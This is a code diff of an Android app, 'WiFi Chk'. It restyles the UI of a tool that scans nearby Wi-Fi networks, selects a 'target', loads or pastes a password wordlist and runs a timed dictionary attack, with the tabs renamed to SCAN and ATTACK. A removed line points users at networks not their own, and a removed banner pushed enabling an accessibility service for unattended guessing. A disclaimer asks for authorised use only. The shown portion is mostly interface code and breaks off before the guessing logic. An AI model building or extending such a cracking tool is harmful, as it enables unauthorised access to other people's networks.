@@ -2,34 +2,42 @@ package com.tyz.wifichk;
 
 import android.Manifest;
 import android.content.BroadcastReceiver;
+import android.content.ClipboardManager;
+import android.content.ClipData;
 import android.content.Context;
 import android.content.Intent;
 import android.content.IntentFilter;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
+import android.graphics.Canvas;
+import android.graphics.Paint;
+import android.graphics.RectF;
 import android.graphics.Typeface;
+import android.graphics.drawable.Drawable;
 import android.graphics.drawable.GradientDrawable;
 import android.net.ConnectivityManager;
 import android.net.Network;
 import android.net.NetworkCapabilities;
+import android.net.NetworkInfo;
 import android.net.NetworkRequest;
 import android.net.Uri;
 import android.net.wifi.ScanResult;
+import android.net.wifi.SupplicantState;
 import android.net.wifi.WifiConfiguration;
 import android.net.wifi.WifiManager;
-import android.net.NetworkInfo;
-import android.net.wifi.SupplicantState;
 import android.net.wifi.WifiNetworkSpecifier;
-import android.provider.Settings;
 import android.os.Build;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
 import android.provider.OpenableColumns;
+import android.text.TextUtils;
 import android.util.TypedValue;
 import android.view.Gravity;
 import android.view.View;
 import android.view.ViewGroup;
+import android.view.inputmethod.EditorInfo;
+import android.widget.EditText;
 import android.widget.FrameLayout;
 import android.widget.LinearLayout;
 import android.widget.ProgressBar;
@@ -47,56 +55,66 @@ public class MainActivity extends android.app.Activity {
 
     private static final int PERM_REQ = 100;
     private static final int FILE_PICK = 200;
-    private static final int BG = 0xFF0A0A0A;
-    private static final int BG_CARD = 0xFF1A1A1A;
-    private static final int BG_LIST = 0xFF2A2A2A;
-    private static final int WHITE = 0xFFFFFFFF;
-    private static final int DIM = 0xFF777777;
-    private static final int GREEN = 0xFF00E676;
-    private static final int RED = 0xFFFF1744;
-    private static final int YELLOW = 0xFFFFD600;
-    private static final int ACCENT = 0xFF448AFF;
+
+    // ─── PALETTE ───────────────────────────────────────────────
+    private static final int BG        = 0xFF0D0D0D;
+    private static final int SURFACE   = 0xFF161616;
+    private static final int CARD      = 0xFF1C1C1E;
+    private static final int DIVIDER   = 0xFF2A2A2C;
+    private static final int TXT       = 0xFFE5E5E7;
+    private static final int TXT_SEC   = 0xFF8E8E93;
+    private static final int ACCENT    = 0xFF0A84FF;
+    private static final int GREEN     = 0xFF30D158;
+    private static final int RED       = 0xFFFF453A;
+    private static final int ORANGE    = 0xFFFF9F0A;
+    private static final int CYAN      = 0xFF64D2FF;
 
     private WifiManager wifiManager;
     private ConnectivityManager connManager;
     private Handler handler = new Handler(Looper.getMainLooper());
 
     // tabs
-    private static final int TAB_SEARCH = 0;
-    private static final int TAB_CHECK = 1;
-    private static final int TAB_SUPPORT = 2;
-    private int currentTab = TAB_SEARCH;
+    private static final int TAB_SCAN = 0;
+    private static final int TAB_ATTACK = 1;
+    private static final int TAB_INFO = 2;
+    private int currentTab = TAB_SCAN;
 
-    // search tab
-    private LinearLayout searchPage;
+    // scan tab
+    private LinearLayout scanPage;
     private LinearLayout networkListLayout;
+    private TextView scanStatus;
 
-    // check tab
-    private LinearLayout checkPage;
-    private TextView targetText;
-    private TextView checkTimeText;
-    private TextView wordlistNameText;
+    // attack tab
+    private LinearLayout attackPage;
+    private TextView targetLabel;
+    private TextView timerLabel;
+    private TextView wlLabel;
     private ProgressBar progressBar;
+    private TextView progressText;
     private LinearLayout passwordListLayout;
     private ScrollView passwordScroll;
-    private TextView startBtnText;
     private View startBtn;
+    private TextView startBtnLabel;
+    private View resultBanner;
+    private TextView resultText;
 
-    // support tab
-    private LinearLayout supportPage;
+    // info tab
+    private LinearLayout infoPage;
 
     // bottom nav
-    private TextView navSearch, navCheck, navSupport;
+    private View navScan, navAttack, navInfo;
+    private TextView navScanLabel, navAttackLabel, navInfoLabel;
+    private View navScanDot, navAttackDot, navInfoDot;
 
     // state
     private String selectedSSID = null;
     private String selectedBSSID = null;
     private List<String> wordlist = new ArrayList<>();
     private String wlFileName = "";
+    private List<View> passwordRows = new ArrayList<>();
     private List<TextView> statusLabels = new ArrayList<>();
 
     private ConnectivityManager.NetworkCallback activeCallback = null;
-    private TextView accessBanner;
     private volatile boolean running = false;
     private volatile boolean stopRequested = false;
     private long startTime = 0;
@@ -107,6 +125,13 @@ public class MainActivity extends android.app.Activity {
         super.onCreate(savedInstanceState);
         wifiManager = (WifiManager) getApplicationContext().getSystemService(WIFI_SERVICE);
         connManager = (ConnectivityManager) getSystemService(CONNECTIVITY_SERVICE);
+
+        // status bar color
+        if (Build.VERSION.SDK_INT >= 21) {
+            getWindow().setStatusBarColor(BG);
+            getWindow().setNavigationBarColor(SURFACE);
+        }
+
         setContentView(buildUI());
         requestPerms();
     }
@@ -131,296 +156,353 @@ public class MainActivity extends android.app.Activity {
         }
     }
 
-    // ─── MAIN UI ───────────────────────────────────────────────
+    // ═══════════════════════════════════════════════════════════
+    //  MAIN UI
+    // ═══════════════════════════════════════════════════════════
 
     private View buildUI() {
         LinearLayout root = new LinearLayout(this);
         root.setOrientation(LinearLayout.VERTICAL);
         root.setBackgroundColor(BG);
 
-        // content area (weight=1)
         FrameLayout content = new FrameLayout(this);
-        content.setId(View.generateViewId());
 
-        searchPage = buildSearchPage();
-        checkPage = buildCheckPage();
-        supportPage = buildSupportPage();
+        scanPage = buildScanPage();
+        attackPage = buildAttackPage();
+        infoPage = buildInfoPage();
 
-        content.addView(searchPage, new FrameLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.MATCH_PARENT));
-        content.addView(checkPage, new FrameLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.MATCH_PARENT));
-        content.addView(supportPage, new FrameLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.MATCH_PARENT));
+        content.addView(scanPage, frameFill());
+        content.addView(attackPage, frameFill());
+        content.addView(infoPage, frameFill());
 
-        checkPage.setVisibility(View.GONE);
-        supportPage.setVisibility(View.GONE);
+        attackPage.setVisibility(View.GONE);
+        infoPage.setVisibility(View.GONE);
 
         root.addView(content, new LinearLayout.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT, 0, 1f));
-
-        // bottom nav
-        root.addView(buildBottomNav(), new LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT));
+        root.addView(buildBottomNav(), matchWrap());
 
         return root;
     }
 
-    // ─── SEARCH PAGE ───────────────────────────────────────────
+    // ═══════════════════════════════════════════════════════════
+    //  SCAN PAGE
+    // ═══════════════════════════════════════════════════════════
 
-    private LinearLayout buildSearchPage() {
-        LinearLayout page = new LinearLayout(this);
-        page.setOrientation(LinearLayout.VERTICAL);
+    private LinearLayout buildScanPage() {
+        LinearLayout page = vStack();
+        page.setBackgroundColor(BG);
 
-        // top bar
-        LinearLayout topBar = new LinearLayout(this);
-        topBar.setOrientation(LinearLayout.HORIZONTAL);
-        topBar.setGravity(Gravity.CENTER_VERTICAL);
-        topBar.setPadding(dp(16), dp(40), dp(16), dp(12));
+        // header
+        LinearLayout header = hStack();
+        header.setPadding(dp(20), dp(52), dp(20), dp(16));
 
-        // instruction text
-        TextView instr = new TextView(this);
-        instr.setText("اضغط ع ايقونه الواي فاي يلي في جهازك ثم عد للتطبيق لكي تظهر الشبكات الغريبه منك");
-        instr.setTextSize(TypedValue.COMPLEX_UNIT_SP, 15);
-        instr.setTextColor(WHITE);
-        instr.setGravity(Gravity.RIGHT);
-        topBar.addView(instr, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+        TextView title = label("الشبكات", 24, TXT, true);
+        header.addView(title, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
 
-        // search button
-        TextView searchBtn = new TextView(this);
-        searchBtn.setText("بحث");
-        searchBtn.setTextSize(TypedValue.COMPLEX_UNIT_SP, 18);
-        searchBtn.setTextColor(WHITE);
-        searchBtn.setTypeface(Typeface.DEFAULT_BOLD);
-        searchBtn.setPadding(dp(16), 0, 0, 0);
-        searchBtn.setClickable(true);
-        searchBtn.setOnClickListener(v -> startScan());
-        topBar.addView(searchBtn);
+        // scan button
+        TextView scanBtn = label("تحديث", 15, ACCENT, true);
+        scanBtn.setPadding(dp(16), dp(8), dp(16), dp(8));
+        scanBtn.setBackground(pill(0x1A0A84FF, dp(16)));
+        scanBtn.setOnClickListener(v -> startScan());
+        header.addView(scanBtn);
 
-        page.addView(topBar, matchWrap());
+        page.addView(header, matchWrap());
+
+        // scan status
+        scanStatus = label("جاري البحث...", 13, TXT_SEC, false);
+        scanStatus.setPadding(dp(20), 0, dp(20), dp(8));
+        page.addView(scanStatus, matchWrap());
 
         // network list
         ScrollView scroll = new ScrollView(this);
-        networkListLayout = new LinearLayout(this);
-        networkListLayout.setOrientation(LinearLayout.VERTICAL);
-        networkListLayout.setPadding(dp(16), dp(8), dp(16), dp(16));
+        scroll.setClipToPadding(false);
+        networkListLayout = vStack();
+        networkListLayout.setPadding(dp(16), 0, dp(16), dp(16));
         scroll.addView(networkListLayout);
-
         page.addView(scroll, new LinearLayout.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT, 0, 1f));
 
         return page;
     }
 
-    // ─── CHECK PAGE ────────────────────────────────────────────
+    // ═══════════════════════════════════════════════════════════
+    //  ATTACK PAGE
+    // ═══════════════════════════════════════════════════════════
 
-    private LinearLayout buildCheckPage() {
-        LinearLayout page = new LinearLayout(this);
-        page.setOrientation(LinearLayout.VERTICAL);
+    private LinearLayout buildAttackPage() {
+        LinearLayout page = vStack();
+        page.setBackgroundColor(BG);
 
-        // top bar: "فحص" title + "بدء ▶" button
-        LinearLayout topBar = new LinearLayout(this);
-        topBar.setOrientation(LinearLayout.HORIZONTAL);
-        topBar.setGravity(Gravity.CENTER_VERTICAL);
-        topBar.setPadding(dp(16), dp(40), dp(16), dp(12));
+        // header
+        LinearLayout header = hStack();
+        header.setPadding(dp(20), dp(52), dp(20), dp(16));
 
-        TextView title = new TextView(this);
-        title.setText("فحص");
-        title.setTextSize(TypedValue.COMPLEX_UNIT_SP, 22);
-        title.setTextColor(WHITE);
-        title.setTypeface(Typeface.DEFAULT_BOLD);
-        topBar.addView(title, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+        TextView title = label("الفحص", 24, TXT, true);
+        header.addView(title, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
 
-        startBtnText = new TextView(this);
-        startBtnText.setText("▶  بدء");
-        startBtnText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 16);
-        startBtnText.setTextColor(WHITE);
-        startBtnText.setTypeface(Typeface.DEFAULT_BOLD);
-        startBtnText.setClickable(true);
-        startBtn = startBtnText;
-        startBtnText.setOnClickListener(v -> onStartStop());
-        topBar.addView(startBtnText);
+        // start/stop button
+        startBtnLabel = label("ابدأ", 15, 0xFF000000, true);
+        startBtnLabel.setGravity(Gravity.CENTER);
+        startBtnLabel.setPadding(dp(24), dp(10), dp(24), dp(10));
+        startBtnLabel.setBackground(pill(ACCENT, dp(20)));
+        startBtnLabel.setOnClickListener(v -> onStartStop());
+        startBtn = startBtnLabel;
+        header.addView(startBtnLabel);
 
-        page.addView(topBar, matchWrap());
+        page.addView(header, matchWrap());
 
-        // info section
-        LinearLayout infoSection = new LinearLayout(this);
-        infoSection.setOrientation(LinearLayout.VERTICAL);
-        infoSection.setPadding(dp(16), 0, dp(16), 0);
+        // ── target card ──
+        LinearLayout targetCard = vStack();
+        targetCard.setBackground(roundRect(CARD, dp(14)));
+        targetCard.setPadding(dp(16), dp(14), dp(16), dp(14));
+        LinearLayout.LayoutParams tcLp = matchWrap();
+        tcLp.leftMargin = dp(16); tcLp.rightMargin = dp(16);
+        page.addView(targetCard, tcLp);
 
-        targetText = new TextView(this);
-        targetText.setText("📶  TARGET :  —");
-        targetText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 16);
-        targetText.setTextColor(WHITE);
-        targetText.setTypeface(Typeface.DEFAULT_BOLD);
-        infoSection.addView(targetText, matchWrap());
+        TextView targetHint = label("الهدف", 11, TXT_SEC, true);
+        targetCard.addView(targetHint, matchWrap());
 
-        checkTimeText = new TextView(this);
-        checkTimeText.setText("🛡  Check time:  0.0");
-        checkTimeText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 16);
-        checkTimeText.setTextColor(WHITE);
-        checkTimeText.setTypeface(Typeface.DEFAULT_BOLD);
-        LinearLayout.LayoutParams ctLp = matchWrap();
-        ctLp.topMargin = dp(8);
-        infoSection.addView(checkTimeText, ctLp);
+        targetLabel = label("لم يتم الاختيار", 17, TXT, true);
+        LinearLayout.LayoutParams tlLp = matchWrap();
+        tlLp.topMargin = dp(2);
+        targetCard.addView(targetLabel, tlLp);
 
-        // wordlist name row
-        LinearLayout wlRow = new LinearLayout(this);
-        wlRow.setOrientation(LinearLayout.HORIZONTAL);
-        wlRow.setGravity(Gravity.CENTER_VERTICAL);
-        LinearLayout.LayoutParams wlLp = matchWrap();
-        wlLp.topMargin = dp(8);
+        // ── timer + progress row ──
+        LinearLayout statRow = hStack();
+        statRow.setGravity(Gravity.CENTER_VERTICAL);
+        LinearLayout.LayoutParams srLp = matchWrap();
+        srLp.leftMargin = dp(16); srLp.rightMargin = dp(16); srLp.topMargin = dp(10);
+        page.addView(statRow, srLp);
 
-        wordlistNameText = new TextView(this);
-        wordlistNameText.setText("📂  —");
-        wordlistNameText.setTextSize(TypedValue.COMPLEX_UNIT_SP, 16);
-        wordlistNameText.setTextColor(WHITE);
-        wordlistNameText.setTypeface(Typeface.DEFAULT_BOLD);
-        wordlistNameText.setClickable(true);
-        wordlistNameText.setOnClickListener(v -> { if (!running) pickFile(); });
-        wlRow.addView(wordlistNameText, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+        timerLabel = label("0.0s", 14, TXT_SEC, true);
+        timerLabel.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+        statRow.addView(timerLabel);
 
-        infoSection.addView(wlRow, wlLp);
+        View spacer = new View(this);
+        statRow.addView(spacer, new LinearLayout.LayoutParams(0, 1, 1f));
 
-        page.addView(infoSection, matchWrap());
+        progressText = label("0 / 0", 14, TXT_SEC, true);
+        progressText.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+        statRow.addView(progressText);
 
         // progress bar
         progressBar = new ProgressBar(this, null, android.R.attr.progressBarStyleHorizontal);
         progressBar.setMax(100);
         progressBar.setProgress(0);
-        LinearLayout.LayoutParams pbLp = new LinearLayout.LayoutParams(
-                ViewGroup.LayoutParams.MATCH_PARENT, dp(4));
-        pbLp.topMargin = dp(12);
-        pbLp.leftMargin = dp(16);
-        pbLp.rightMargin = dp(16);
+        progressBar.setIndeterminate(false);
+        LinearLayout.LayoutParams pbLp = matchWrap();
+        pbLp.topMargin = dp(8); pbLp.leftMargin = dp(16); pbLp.rightMargin = dp(16);
+        pbLp.height = dp(3);
         page.addView(progressBar, pbLp);
 
-        // info banner (API 29+ only) — hidden until needed
-        if (Build.VERSION.SDK_INT >= 29) {
-            accessBanner = new TextView(this);
-            accessBanner.setText("⚠ فعّل خدمة الوصول لفحص تلقائي بدون توقف");
-            accessBanner.setTextSize(TypedValue.COMPLEX_UNIT_SP, 13);
-            accessBanner.setTextColor(YELLOW);
-            accessBanner.setGravity(Gravity.CENTER);
-            accessBanner.setPadding(dp(12), dp(8), dp(12), dp(8));
-            accessBanner.setClickable(true);
-            accessBanner.setOnClickListener(v -> {
-                try {
-                    startActivity(new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS));
-                } catch (Exception e) {}
-            });
-            LinearLayout.LayoutParams abLp = matchWrap();
-            abLp.topMargin = dp(4);
-            page.addView(accessBanner, abLp);
-            accessBanner.setVisibility(View.GONE); // hidden by default, shown if needed
-        }
+        // ── wordlist row ──
+        LinearLayout wlRow = hStack();
+        wlRow.setGravity(Gravity.CENTER_VERTICAL);
+        wlRow.setPadding(dp(16), dp(10), dp(16), dp(4));
 
-        // password list
+        wlLabel = label("لا يوجد ملف", 14, TXT_SEC, false);
+        wlRow.addView(wlLabel, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+
+        // paste button
+        TextView pasteBtn = label("لصق", 13, CYAN, true);
+        pasteBtn.setPadding(dp(14), dp(6), dp(14), dp(6));
+        pasteBtn.setBackground(pill(0x1A64D2FF, dp(12)));
+        pasteBtn.setOnClickListener(v -> { if (!running) pasteWordlist(); });
+        LinearLayout.LayoutParams pbtnLp = wrapWrap();
+        pbtnLp.rightMargin = dp(8);
+        wlRow.addView(pasteBtn, pbtnLp);
+
+        // file button
+        TextView fileBtn = label("ملف", 13, ACCENT, true);
+        fileBtn.setPadding(dp(14), dp(6), dp(14), dp(6));
+        fileBtn.setBackground(pill(0x1A0A84FF, dp(12)));
+        fileBtn.setOnClickListener(v -> { if (!running) pickFile(); });
+        wlRow.addView(fileBtn, wrapWrap());
+
+        page.addView(wlRow, matchWrap());
+
+        // ── result banner (hidden) ──
+        resultText = label("", 15, 0xFF000000, true);
+        resultText.setGravity(Gravity.CENTER);
+        resultText.setPadding(dp(16), dp(10), dp(16), dp(10));
+        resultBanner = resultText;
+        LinearLayout.LayoutParams rbLp = matchWrap();
+        rbLp.leftMargin = dp(16); rbLp.rightMargin = dp(16); rbLp.topMargin = dp(8);
+        page.addView(resultBanner, rbLp);
+        resultBanner.setVisibility(View.GONE);
+
+        // ── password list ──
         passwordScroll = new ScrollView(this);
-        passwordScroll.setBackground(makeRoundRect(BG_LIST, dp(0)));
+        passwordScroll.setClipToPadding(false);
         LinearLayout.LayoutParams psLp = new LinearLayout.LayoutParams(
                 ViewGroup.LayoutParams.MATCH_PARENT, 0, 1f);
-        psLp.topMargin = dp(8);
-        psLp.leftMargin = dp(12);
-        psLp.rightMargin = dp(12);
+        psLp.topMargin = dp(6);
 
-        passwordListLayout = new LinearLayout(this);
-        passwordListLayout.setOrientation(LinearLayout.VERTICAL);
-        passwordListLayout.setPadding(dp(10), dp(6), dp(10), dp(6));
+        passwordListLayout = vStack();
+        passwordListLayout.setPadding(dp(12), dp(4), dp(12), dp(16));
         passwordScroll.addView(passwordListLayout);
-
         page.addView(passwordScroll, psLp);
 
         return page;
     }
 
-    // ─── SUPPORT PAGE ──────────────────────────────────────────
+    // ═══════════════════════════════════════════════════════════
+    //  INFO PAGE
+    // ═══════════════════════════════════════════════════════════
 
-    private LinearLayout buildSupportPage() {
-        LinearLayout page = new LinearLayout(this);
-        page.setOrientation(LinearLayout.VERTICAL);
-        page.setGravity(Gravity.CENTER);
-        page.setPadding(dp(24), dp(60), dp(24), dp(24));
+    private LinearLayout buildInfoPage() {
+        LinearLayout page = vStack();
+        page.setBackgroundColor(BG);
+        page.setPadding(dp(24), dp(52), dp(24), dp(24));
 
-        TextView t = new TextView(this);
-        t.setText("الدعم");
-        t.setTextSize(TypedValue.COMPLEX_UNIT_SP, 22);
-        t.setTextColor(WHITE);
-        t.setTypeface(Typeface.DEFAULT_BOLD);
-        t.setGravity(Gravity.CENTER);
-        page.addView(t, matchWrap());
+        TextView title = label("WiFi Chk", 28, TXT, true);
+        title.setGravity(Gravity.CENTER);
+        page.addView(title, matchWrap());
 
-        TextView info = new TextView(this);
-        info.setText("\nفاحص WiFi v1.0\n\n" +
-                "تذكير // انا غير مسؤال عن استخدامك الخطاء\n" +
-                "استخدمه على شبكات مسرحة لك اختراقها\n\n" +
-                "الخطوات:\n" +
-                "1. تاب \"بحث\" — مسح الشبكات\n" +
-                "2. اضغط على الشبكة\n" +
-                "3. تاب \"فحص\" — حمّل ملف كلمات المرور\n" +
-                "4. اضغط \"بدء\" وانتظر\n\n" +
-                "@4.tyz");
-        info.setTextSize(TypedValue.COMPLEX_UNIT_SP, 14);
-        info.setTextColor(DIM);
-        info.setGravity(Gravity.CENTER);
-        LinearLayout.LayoutParams iLp = matchWrap();
-        iLp.topMargin = dp(16);
-        page.addView(info, iLp);
+        TextView ver = label("v2.0", 14, TXT_SEC, false);
+        ver.setGravity(Gravity.CENTER);
+        LinearLayout.LayoutParams vLp = matchWrap(); vLp.topMargin = dp(2);
+        page.addView(ver, vLp);
+
+        // divider
+        View div = new View(this);
+        div.setBackgroundColor(DIVIDER);
+        LinearLayout.LayoutParams dLp = matchWrap(); dLp.topMargin = dp(24); dLp.bottomMargin = dp(24); dLp.height = dp(1);
+        page.addView(div, dLp);
+
+        // steps card
+        LinearLayout card = vStack();
+        card.setBackground(roundRect(CARD, dp(14)));
+        card.setPadding(dp(18), dp(16), dp(18), dp(16));
+        page.addView(card, matchWrap());
+
+        String[] steps = {
+            "1.  افتح تاب \"الشبكات\" وامسح",
+            "2.  اختر الشبكة المستهدفة",
+            "3.  افتح تاب \"الفحص\"",
+            "4.  حمّل ملف كلمات مرور أو الصق",
+            "5.  اضغط \"ابدأ\" وانتظر",
+        };
+        for (int i = 0; i < steps.length; i++) {
+            TextView step = label(steps[i], 14, TXT, false);
+            step.setGravity(Gravity.RIGHT);
+            step.setLineSpacing(dp(4), 1f);
+            LinearLayout.LayoutParams sLp = matchWrap();
+            if (i > 0) sLp.topMargin = dp(6);
+            card.addView(step, sLp);
+        }
+
+        // disclaimer
+        TextView disc = label("تذكير: غير مسؤول عن سوء الاستخدام.\nاستخدمه فقط على شبكات مصرح لك باختبارها.", 12, TXT_SEC, false);
+        disc.setGravity(Gravity.CENTER);
+        disc.setLineSpacing(dp(3), 1f);
+        LinearLayout.LayoutParams dcLp = matchWrap(); dcLp.topMargin = dp(20);
+        page.addView(disc, dcLp);
+
+        // credit
+        TextView credit = label("@4.tyz", 13, ACCENT, true);
+        credit.setGravity(Gravity.CENTER);
+        LinearLayout.LayoutParams crLp = matchWrap(); crLp.topMargin = dp(16);
+        page.addView(credit, crLp);
 
         return page;
     }
 
-    // ─── BOTTOM NAV ────────────────────────────────────────────
+    // ═══════════════════════════════════════════════════════════
+    //  BOTTOM NAV
+    // ═══════════════════════════════════════════════════════════
 
     private LinearLayout buildBottomNav() {
-        LinearLayout nav = new LinearLayout(this);
-        nav.setOrientation(LinearLayout.HORIZONTAL);
-        nav.setBackgroundColor(0xFF111111);
+        LinearLayout nav = hStack();
+        nav.setBackgroundColor(SURFACE);
         nav.setGravity(Gravity.CENTER);
-        nav.setPadding(0, dp(8), 0, dp(8));
+        nav.setPadding(0, dp(6), 0, dp(10));
 
-        navSearch = makeNavItem("🔍", "بحث", () -> switchTab(TAB_SEARCH));
-        navCheck = makeNavItem("📊", "فحص", () -> switchTab(TAB_CHECK));
-        navSupport = makeNavItem("ⓘ", "الدعم", () -> switchTab(TAB_SUPPORT));
+        // top line
+        View line = new View(this);
+        line.setBackgroundColor(DIVIDER);
 
-        nav.addView(navSearch, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
-        nav.addView(navCheck, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
-        nav.addView(navSupport, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+        LinearLayout wrapper = vStack();
+        wrapper.addView(line, new LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, dp(1)));
+        wrapper.addView(nav, new LinearLayout.LayoutParams(ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT));
+
+        // items
+        LinearLayout s = buildNavItem("الشبكات");
+        LinearLayout a = buildNavItem("الفحص");
+        LinearLayout i = buildNavItem("حول");
+
+        navScanLabel = (TextView) s.getChildAt(1);
+        navAttackLabel = (TextView) a.getChildAt(1);
+        navInfoLabel = (TextView) i.getChildAt(1);
+        navScanDot = s.getChildAt(0);
+        navAttackDot = a.getChildAt(0);
+        navInfoDot = i.getChildAt(0);
+
+        s.setOnClickListener(v -> switchTab(TAB_SCAN));
+        a.setOnClickListener(v -> switchTab(TAB_ATTACK));
+        i.setOnClickListener(v -> switchTab(TAB_INFO));
+
+        navScan = s; navAttack = a; navInfo = i;
+
+        nav.addView(s, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+        nav.addView(a, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+        nav.addView(i, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
 
         updateNavColors();
-        return nav;
+        return wrapper;
     }
 
-    private TextView makeNavItem(String icon, String label, Runnable action) {
-        TextView tv = new TextView(this);
-        tv.setText(icon + "\n" + label);
-        tv.setTextSize(TypedValue.COMPLEX_UNIT_SP, 13);
-        tv.setGravity(Gravity.CENTER);
-        tv.setPadding(0, dp(4), 0, dp(4));
-        tv.setClickable(true);
-        tv.setOnClickListener(v -> action.run());
-        return tv;
+    private LinearLayout buildNavItem(String text) {
+        LinearLayout col = vStack();
+        col.setGravity(Gravity.CENTER_HORIZONTAL);
+        col.setPadding(0, dp(8), 0, dp(2));
+        col.setClickable(true);
+
+        // dot indicator
+        View dot = new View(this);
+        dot.setBackground(pill(ACCENT, dp(2)));
+        col.addView(dot, new LinearLayout.LayoutParams(dp(4), dp(4)));
+
+        TextView lbl = label(text, 12, TXT_SEC, true);
+        lbl.setGravity(Gravity.CENTER);
+        LinearLayout.LayoutParams lp = wrapWrap();
+        lp.topMargin = dp(4);
+        col.addView(lbl, lp);
+
+        return col;
     }
 
     private void switchTab(int tab) {
-        if (running && tab != TAB_CHECK) return; // can't switch while running
+        if (running && tab != TAB_ATTACK) return;
         currentTab = tab;
-        searchPage.setVisibility(tab == TAB_SEARCH ? View.VISIBLE : View.GONE);
-        checkPage.setVisibility(tab == TAB_CHECK ? View.VISIBLE : View.GONE);
-        supportPage.setVisibility(tab == TAB_SUPPORT ? View.VISIBLE : View.GONE);
+        scanPage.setVisibility(tab == TAB_SCAN ? View.VISIBLE : View.GONE);
+        attackPage.setVisibility(tab == TAB_ATTACK ? View.VISIBLE : View.GONE);
+        infoPage.setVisibility(tab == TAB_INFO ? View.VISIBLE : View.GONE);
         updateNavColors();
     }
 
     private void updateNavColors() {
-        navSearch.setTextColor(currentTab == TAB_SEARCH ? WHITE : DIM);
-        navCheck.setTextColor(currentTab == TAB_CHECK ? WHITE : DIM);
-        navSupport.setTextColor(currentTab == TAB_SUPPORT ? WHITE : DIM);
+        navScanLabel.setTextColor(currentTab == TAB_SCAN ? TXT : TXT_SEC);
+        navAttackLabel.setTextColor(currentTab == TAB_ATTACK ? TXT : TXT_SEC);
+        navInfoLabel.setTextColor(currentTab == TAB_INFO ? TXT : TXT_SEC);
+        navScanDot.setVisibility(currentTab == TAB_SCAN ? View.VISIBLE : View.INVISIBLE);
+        navAttackDot.setVisibility(currentTab == TAB_ATTACK ? View.VISIBLE : View.INVISIBLE);
+        navInfoDot.setVisibility(currentTab == TAB_INFO ? View.VISIBLE : View.INVISIBLE);
     }
 
-    // ─── SCAN ──────────────────────────────────────────────────
+    // ═══════════════════════════════════════════════════════════
+    //  SCAN
+    // ═══════════════════════════════════════════════════════════
 
     private void startScan() {
-        if (!wifiManager.isWifiEnabled()) return;
+        if (!wifiManager.isWifiEnabled()) {
+            scanStatus.setText("الواي فاي مطفي");
+            scanStatus.setTextColor(RED);
+            return;
+        }
+        scanStatus.setText("جاري البحث...");
+        scanStatus.setTextColor(TXT_SEC);
         registerReceiver(new BroadcastReceiver() {
             @Override
             public void onReceive(Context ctx, Intent i) {
@@ -444,52 +526,88 @@ public class MainActivity extends android.app.Activity {
         List<ScanResult> filtered = new ArrayList<>(best.values());
         Collections.sort(filtered, (a, b) -> b.level - a.level);
 
+        scanStatus.setText(filtered.size() + " شبكة");
+        scanStatus.setTextColor(TXT_SEC);
+
         networkListLayout.removeAllViews();
         for (ScanResult r : filtered) {
-            LinearLayout row = new LinearLayout(this);
-            row.setOrientation(LinearLayout.HORIZONTAL);
-            row.setGravity(Gravity.CENTER_VERTICAL);
-            row.setPadding(dp(8), dp(16), dp(8), dp(16));
-            row.setClickable(true);
+            LinearLayout card = hStack();
+            card.setBackground(roundRect(CARD, dp(12)));
+            card.setPadding(dp(16), dp(14), dp(16), dp(14));
+            card.setGravity(Gravity.CENTER_VERTICAL);
+            card.setClickable(true);
 
-            // wifi icon
-            TextView icon = new TextView(this);
-            int bars = WifiManager.calculateSignalLevel(r.level, 4);
-            icon.setText("📶");
-            icon.setTextSize(TypedValue.COMPLEX_UNIT_SP, 20);
-            LinearLayout.LayoutParams iLp = lp(ViewGroup.LayoutParams.WRAP_CONTENT, ViewGroup.LayoutParams.WRAP_CONTENT);
-            iLp.rightMargin = dp(14);
-            row.addView(icon, iLp);
+            // signal strength indicator (bars)
+            int bars = WifiManager.calculateSignalLevel(r.level, 5);
+            TextView sig = label(signalBars(bars), 16, signalColor(bars), true);
+            sig.setTypeface(Typeface.MONOSPACE, Typeface.BOLD);
+            sig.setLetterSpacing(0.1f);
+            LinearLayout.LayoutParams sigLp = wrapWrap();
+            sigLp.rightMargin = dp(14);
+            card.addView(sig, sigLp);
 
-            // name
-            TextView name = new TextView(this);
-            name.setText(r.SSID);
-            name.setTextSize(TypedValue.COMPLEX_UNIT_SP, 16);
-            name.setTextColor(WHITE);
-            name.setTypeface(Typeface.DEFAULT_BOLD);
-            row.addView(name, new LinearLayout.LayoutParams(0, ViewGroup.LayoutParams.WRAP_CONTENT, 1f));
+            // network info column
+            LinearLayout col = vStack();
+
+            TextView name = label(r.SSID, 16, TXT, true);
